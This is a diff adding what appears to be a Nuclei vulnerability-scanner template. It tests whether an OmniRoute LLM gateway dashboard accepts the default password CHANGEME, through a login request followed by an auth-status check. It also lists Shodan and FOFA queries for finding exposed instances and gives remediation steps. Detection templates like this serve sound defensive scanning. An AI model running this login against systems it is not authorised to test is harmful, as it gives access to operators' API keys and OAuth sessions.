@@ -1,0 +1,60 @@
+id: omniroute-default-login
+
+info:
+  name: OmniRoute - Default Login
+  author: pdneo
+  severity: high
+  description: |
+    OmniRoute accepts the dashboard password CHANGEME, the INITIAL_PASSWORD value shipped in its .env.example (used by npm, source and docker-compose installs). The dashboard holds the operator's LLM provider API keys and OAuth sessions and controls routing for the whole gateway. Releases from mid-September 2026 refuse this password from non-loopback clients, so this affects older deployments.
+  remediation: |
+    Change the management password under Dashboard -> Settings -> Security, set a strong INITIAL_PASSWORD (or leave it empty and use the onboarding wizard), and upgrade OmniRoute.
+  reference:
+    - https://github.com/diegosouzapw/OmniRoute/blob/main/.env.example
+    - https://github.com/diegosouzapw/OmniRoute/blob/main/src/app/api/auth/login/route.ts
+    - https://github.com/diegosouzapw/OmniRoute
+  classification:
+    cpe: cpe:2.3:a:omniroute:omniroute:*:*:*:*:*:*:*:*
+  metadata:
+    max-request: 2
+    vendor: omniroute
+    product: omniroute
+    shodan-query: http.title:"OmniRoute"
+    fofa-query: title="OmniRoute"
+  tags: omniroute,llm,ai,default-login
+
+flow: http(1) && http(2)
+
+http:
+  - raw:
+      - |
+        POST /api/auth/login HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/json
+        Accept: application/json
+
+        {"password":"{{password}}"}
+
+    payloads:
+      password:
+        - CHANGEME
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'status_code == 200'
+          - 'contains(body, "\"success\":true")'
+          - 'contains(header, "auth_token=eyJ")'
+        condition: and
+        internal: true
+
+  - method: GET
+    path:
+      - "{{BaseURL}}/api/auth/status"
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'status_code == 200'
+          - 'contains(content_type, "application/json")'
+          - 'contains(body, "\"authenticated\":true")'
+        condition: and
